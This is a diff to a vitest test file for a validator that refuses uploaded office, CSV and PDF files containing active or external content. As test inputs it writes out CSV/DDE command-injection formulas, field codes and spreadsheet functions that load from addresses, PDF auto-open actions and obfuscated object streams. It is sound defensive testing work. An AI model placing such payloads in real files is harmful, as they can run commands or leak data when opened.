@@ -1,3 +1,4 @@
+import { deflateSync } from 'node:zlib';
 import { describe, expect, it } from 'vitest';
 import {
   OFFICE_TYPES,
@@ -14,6 +15,10 @@ const PDF = 'application/pdf';
 const { docx, xlsx, pptx } = OFFICE_TYPES;
 const pdf = Buffer.from('%PDF-1.7\n1 0 obj\n<<>>\nendobj\n%%EOF');
 const RELS = 'word/_rels/document.xml.rels';
+
+const textFile = (name: string, text: string) => officeFile('docx', [{ name, text }]);
+const tableFile = (text: string) =>
+  officeFile('xlsx', [{ name: 'xl/worksheets/sheet1.xml', text }]);
 
 describe('what a file in a chat is', () => {
   it('takes each kind when it is what it says', () => {
@@ -108,8 +113,20 @@ describe('what a file in a chat is', () => {
     }
   });
 
+  it('refuses a picture that is linked, whatever its link is called', () => {
+    const link = relationsPart(RELS, relation('hyperlink', 'https://example.test/a', 'External'));
+    const picture = (attribute: string) => ({
+      name: 'word/header1.xml',
+      text: `<w:hdr><a:blip ${attribute}="r1"/></w:hdr>`,
+    });
+    expect(refusalOfChatFile(officeFile('docx', [link, picture('r:link')]), docx)).toBe(
+      'outside_link',
+    );
+    expect(refusalOfChatFile(officeFile('docx', [link, picture('r:embed')]), docx)).toBeNull();
+  });
+
   it('refuses a document that takes a part of another kind into its text', () => {
-    for (const type of ['aFChunk', 'subDocument', 'AFCHUNK']) {
+    for (const type of ['aFChunk', 'subDocument', 'AFCHUNK', 'aFChunk ', 'aFChunk&#10;']) {
       const link = relationsPart(RELS, relation(type, 'a.html'));
       expect(refusalOfChatFile(officeFile('docx', [link]), docx), type).toBe('embedded');
     }
@@ -180,6 +197,29 @@ describe('what a file in a chat is', () => {
     expect(refusalOfChatFile(officeFile('docx', [words(fine)]), docx)).toBeNull();
   });
 
+  it('refuses a text with a field that loads from an address', () => {
+    const at = '&quot;https://example.test/a.png&quot;';
+    for (const body of [
+      field(run(`INCLUDEPICTURE ${at} \\d`)),
+      field(run(' INCLUDETEXT '), run('"ht'), run('tp://example.test/a"')),
+      field(run('includepicture "\\\\\\\\192.0.2.1\\\\a.png"')),
+      field(run('INCLUDEPICTURE "http:\\\\example.test"')),
+      field(run('INCLUDEPICTURE '), field(run('QUOTE a'))),
+      field(run('IMPORT "//192.0.2.1/a.png"')),
+      field(run('LINK Excel.Sheet "ftp://example.test/a"')),
+      `<w:fldSimple w:instr=" INCLUDETEXT ${at} "/>`,
+    ]) {
+      expect(refusalOfChatFile(officeFile('docx', [words(body)]), docx), body).toBe('outside_link');
+    }
+    const fine = [
+      field(run('INCLUDEPICTURE "cid:image1@example.test" \\* MERGEFORMATINET')),
+      field(run('INCLUDEPICTURE "C:\\\\pictures\\\\a.png"')),
+      field(run('INCLUDEPICTURE "a.png"')),
+      field(run('REF includetext https://example.test/')),
+    ].join('');
+    expect(refusalOfChatFile(officeFile('docx', [words(fine)]), docx)).toBeNull();
+  });
+
   it('refuses a table that asks another program for a value', () => {
     const sheet = (inside: string) => ({
       name: 'xl/worksheets/sheet1.xml',
@@ -211,6 +251,73 @@ describe('what a file in a chat is', () => {
       '<f/><v>a|b</v>',
     ].join('');
     expect(refusalOfChatFile(officeFile('xlsx', [sheet(fine)]), xlsx)).toBeNull();
+  });
+
+  const table = (text: string, name = 'xl/worksheets/sheet1.xml') =>
+    refusalOfChatFile(officeFile('xlsx', [{ name, text }]), xlsx);
+
+  it('refuses a table with a function that calls a program or fetches from an address', () => {
+    for (const [formula, reason] of [
+      ['_xlfn.WEBSERVICE("https://example.test/"&amp;A1)', 'outside_link'],
+      ['_xlfn.IMAGE("https://example.test/a.png")', 'outside_link'],
+      ['1+webservice (A1)', 'outside_link'],
+      ['WEBSER<!-- a -->VICE(A1)', 'outside_link'],
+      ['RTD("a.b",,"c")', 'macros'],
+      ['CALL("a","b","c")', 'macros'],
+      ['REGISTER.ID("a","b")', 'macros'],
+    ] as const) {
+      expect(table(`<c><f>${formula}</f></c>`), formula).toBe(reason);
+    }
+    const fine = 'SUM(IMAGES!A1)+"WEBSERVICE(a)"+CALLS(1)+MY_RTD(2)';
+    expect(table(`<c><f>${fine}</f><v>CALL(1)</v></c>`)).toBeNull();
+  });
+
+  it('refuses a table whose data comes from outside when it is opened', () => {
+    for (const text of [
+      '<connections><connection id="1" type="4" refreshOnLoad="1"><webPr url="a"/></connection></connections>',
+      '<x:connection refreshOnLoad = "true"/>',
+      '<connection id="1" interval="5"/>',
+      '<queryTable name="a" refreshOnLoad="1"/>',
+      '<pivotCacheDefinition refreshOnLoad="1"><cacheSource type="external"/></pivotCacheDefinition>',
+    ]) {
+      expect(table(text, 'xl/connections.xml'), text).toBe('outside_link');
+    }
+    for (const text of [
+      '<connection id="1" type="5" refreshOnLoad="0" interval="0"/>',
+      '<connection id="1" type="5"/>',
+      '<pivotCacheDefinition refreshOnLoad="1"><cacheSource type="worksheet"/></pivotCacheDefinition>',
+      '<pivotCacheDefinition><cacheSource type="external"/></pivotCacheDefinition>',
+    ]) {
+      expect(table(text, 'xl/connections.xml'), text).toBeNull();
+    }
+  });
+
+  it('refuses lines of which a cell begins a formula that asks a program or an address', () => {
+    const lines = (text: string) => refusalOfChatFile(Buffer.from(text), 'text/csv');
+    for (const text of [
+      "=cmd|'/c a'!A0",
+      "name,sum\n=cmd|'/c a'!A0,1\n",
+      "a;+cmd|'/c a'!A0",
+      "a\t-2+3+cmd|'/c a'!A0",
+      "a,@SUM(1+1)*cmd|'/c a'!A0",
+      `a,"=cmd|'/c ""a""\n'!A0"`,
+      "\uFEFF =cmd|'/c a,b;c'!A0",
+      '=RTD("a.b",,"c")',
+      '1,=1|2&CALL("a")',
+    ]) {
+      expect(lines(text), text).toBe('macros');
+    }
+    expect(lines('a,"=WEBSERVICE(""https://example.test/"")"')).toBe('outside_link');
+    for (const text of [
+      'a,-5,=1+1,+1 555 0100\r\n',
+      'name|sum|x!\nAnn|-5\n@handle|a',
+      "a,'=cmd|'/c a'!A0",
+      'Call (555) 0100, a|b!',
+      '-5,a|b\nwell!',
+      '"- one\n- two | three",4',
+    ]) {
+      expect(lines(text), text).toBeNull();
+    }
   });
 
   it('refuses a document of which any part is in another encoding than UTF-8', () => {
@@ -253,6 +360,12 @@ describe('what a file in a chat is', () => {
     ['<</Type /EmbeddedFile>>', 'embedded'],
     ['<</EmbeddedFiles 9 0 R>>', 'embedded'],
     ['<</Type/Filespec/EF<</F 9 0 R>>>>', 'embedded'],
+    ['<</Type/3D/OnInstantiate 9 0 R>>', 'macros'],
+    ['<</XFA[(form)9 0 R]/Fields[]>>', 'macros'],
+    ['<</S/GoToR/F(a.pdf)/D[0/Fit]>>', 'outside_link'],
+    ['<</S/GoToE/F(a.pdf)>>', 'outside_link'],
+    ['<</S/SubmitForm/F(https://example.test)>>', 'outside_link'],
+    ['<</S/ImportData/F(a.fdf)>>', 'outside_link'],
   ] as const;
 
   it('refuses a PDF with a script, a program to start, a player or another file in it', () => {
@@ -291,8 +404,84 @@ describe('what a file in a chat is', () => {
     }
   });
 
+  it('refuses a PDF that opens an address by itself, and lets a link be a link', () => {
+    const uri = '<</S/URI/URI(https://example.test/)>>';
+    const cases = [
+      [`<</OpenAction${uri}>>`],
+      ['<</OpenAction 4 0 R>>', uri],
+      ['<</OpenAction 4 %a\n 0 R>>', uri],
+      ['<</OpenAction<</S/GoTo/D[3 0 R/Fit]/Next 4 0 R>>>>', `[5 0 R]`, uri],
+      ['<</Type/Page/AA<</O 4 0 R>>>>', uri],
+      ['<</Type/Page/AA 4 0 R>>', `<</PO ${uri}>>`],
+      ['<</Annots[<</Subtype/Widget/AA<</Fo 4 0 R>>>>]>>', uri],
+      ['<</OpenAction<</S 4 0 R/URI(https://example.test/)>>>>', '/URI'],
+      [`<<5/OpenAction${uri}>>`],
+      ['<</OpenAction 4 0 R>>', '<</S/GoTo>>', `endobj 4 0 obj${uri}`],
+    ];
+    for (const objects of cases) {
+      expect(refusalOfChatFile(pdfFile({ objects }), PDF), objects[0]).toBe('outside_link');
+    }
+    // One half in an object stream, and both.
+    expect(
+      refusalOfChatFile(pdfFile({ objects: ['<</OpenAction 100 0 R>>'], packed: [uri] }), PDF),
+    ).toBe('outside_link');
+    expect(refusalOfChatFile(pdfFile({ packed: ['<</AA<</WC 101 0 R>>>>', uri] }), PDF)).toBe(
+      'outside_link',
+    );
+    // Written in other letters, and beside bytes that are no text.
+    for (const name of ['/Open#41ction', '/B(\xff\xfe)/OpenAction']) {
+      const object = `<<${name}${uri}>>`;
+      expect(refusalOfChatFile(pdfFile({ objects: [object] }), PDF), name).toBe('outside_link');
+      expect(refusalOfChatFile(pdfFile({ packed: [object] }), PDF), name).toBe('outside_link');
+    }
+    // The action stands where this reading does not come to it, and a viewer may.
+    expect(refusalOfChatFile(pdfFile({ objects: [`<</A(/OpenAction${uri}`] }), PDF)).toBe('broken');
+    const fine = [
+      ['<</OpenAction[3 0 R/Fit]>>', uri],
+      ['<</OpenAction<</S/GoTo/D[4 0 R/XYZ null null 0]>>>>', `<</Type/Page/Annots[5 0 R]>>`],
+      ['<</Subtype/Link/A<</S/URI/URI(https://example.test/)>>>>'],
+      ['<</Type/Page/AA<</O<</S/GoTo/D[3 0 R/Fit]>>>>>>', uri],
+    ];
+    for (const objects of fine) {
+      expect(refusalOfChatFile(pdfFile({ objects, packed: objects }), PDF), objects[0]).toBeNull();
+    }
+  });
+
+  it('refuses an object stream whose dictionary hides behind something that is no key', () => {
+    const packed = ['<</S/JavaScript/JS(a)>>'];
+    const rest = '/N 1/First 6/Filter/FlateDecode>>';
+    for (const dictionary of [
+      `<</T(stream) 5/Type/ObjStm${rest}`,
+      `<</T(stream)}/Type/ObjStm${rest}`,
+      `<<{%stream\n/Type/ObjStm${rest}`,
+      `<</stream{/Type/ObjStm${rest}`,
+      `<</T(stream) 5${rest}`,
+      `<</T(endobj)]/Type/Obj#53tm${rest}`,
+      `<</T/Type/ObjStm${rest}`,
+      `<</T<</A(>>) 5>>/Type/ObjStm${rest}`,
+      `<</T(\\)/Type/ObjStm${rest}`,
+      `<</T[1 2>>/Type/ObjStm${rest}`,
+    ]) {
+      expect(refusalOfChatFile(pdfFile({ packed, dictionary }), PDF), dictionary).toBe('broken');
+    }
+    // Something odd in what is no object stream does no harm.
+    const fine = ['<</Type/Font 5/Name/A>>', '<</Length 1}>>stream\na\nendstream'];
+    expect(refusalOfChatFile(pdfFile({ objects: fine }), PDF)).toBeNull();
+  });
+
+  it('takes an object stream that states a smaller window than it uses', () => {
+    const far = Array.from({ length: 20_000 }, (_, n) => String((n * 7919) % 100_003)).join(' ');
+    const bytes = pdfFile({ packed: [`(${far}${far.slice(0, 5_000)})`] });
+    const start = bytes.indexOf('stream\r\n') + 'stream\r\n'.length;
+    expect(bytes.readUInt16BE(start)).toBe(0x789c);
+    bytes.writeUInt16BE(0x1819, start);
+    expect(refusalOfChatFile(bytes, PDF)).toBeNull();
+  });
+
   it('refuses a PDF whose objects it cannot read', () => {
     const packed = ['<</Type/Font>>'];
+    const harmless = deflateSync(Buffer.from('1 0 <<>>')).toString('latin1');
+    expect(harmless).not.toMatch(/[\r\n]/u);
     for (const dictionary of [
       '<</Type/ObjStm/N 1/First 6>>',
       '<</Type/ObjStm/N 1/First 6/Filter/LZWDecode>>',
@@ -304,6 +493,8 @@ describe('what a file in a chat is', () => {
       '<</Type/ObjStm/N 1/First 6/Filter/FlateDecode/Filter/Crypt>>',
       '<</X } /Type/ObjStm/N 1/First 6/Filter/FlateDecode>>',
       '<</Type/ObjStm/N 1/First 6/Filter/FlateDecode>>stream\nno',
+      // Something that can be unpacked before the end of the line, after which a viewer begins.
+      `<</Type/ObjStm/N 1/First 6/Filter/FlateDecode>>stream ${harmless}\n%`,
     ]) {
       expect(refusalOfChatFile(pdfFile({ packed, dictionary }), PDF), dictionary).toBe('broken');
     }
@@ -427,5 +618,40 @@ describe('what a file in a chat is', () => {
       expect([null, 'broken', 'too_large', 'macros']).toContain(refusal);
     }
     expect(performance.now() - started).toBeLessThan(20_000);
+  }, 30_000);
+
+  // Each of these took ten seconds and more where a place was read again for every sign in it.
+  const many = 160_000;
+  it.each([
+    ['a formula of brackets', xlsx, () => tableFile(`<f>|${'['.repeat(many)}</f>`)],
+    ['relations of nothing but <', docx, () => textFile(RELS, '<'.repeat(many))],
+    [
+      'fields in one with a long instruction',
+      docx,
+      () =>
+        textFile(
+          'word/header1.xml',
+          `${mark('begin')}${run(`X${' '.repeat(1_300_000)}`)}${field(run('x')).repeat(16_000)}`,
+        ),
+    ],
+    [
+      'dictionaries that begin and never end',
+      PDF,
+      () => Buffer.from(`%PDF-1.7\n${'obj<</A<stream '.repeat(250_000)}`),
+    ],
+  ])('reads %s in no time', (_, type, make) => {
+    const file = make();
+    const started = performance.now();
+    refusalOfChatFile(file, type);
+    expect(performance.now() - started).toBeLessThan(3_000);
+  });
+
+  it('takes no more attributes in one tag than a document has', () => {
+    const tag = (count: number) =>
+      `<Relationship ${Array.from({ length: count }, (_, n) => `a${String(n)}="b"`).join(' ')}/>`;
+    const refusal = (count: number) =>
+      refusalOfChatFile(officeFile('docx', [relationsPart(RELS, tag(count))]), docx);
+    expect(refusal(200)).toBeNull();
+    expect(refusal(300)).toBe('broken');
   });
 });
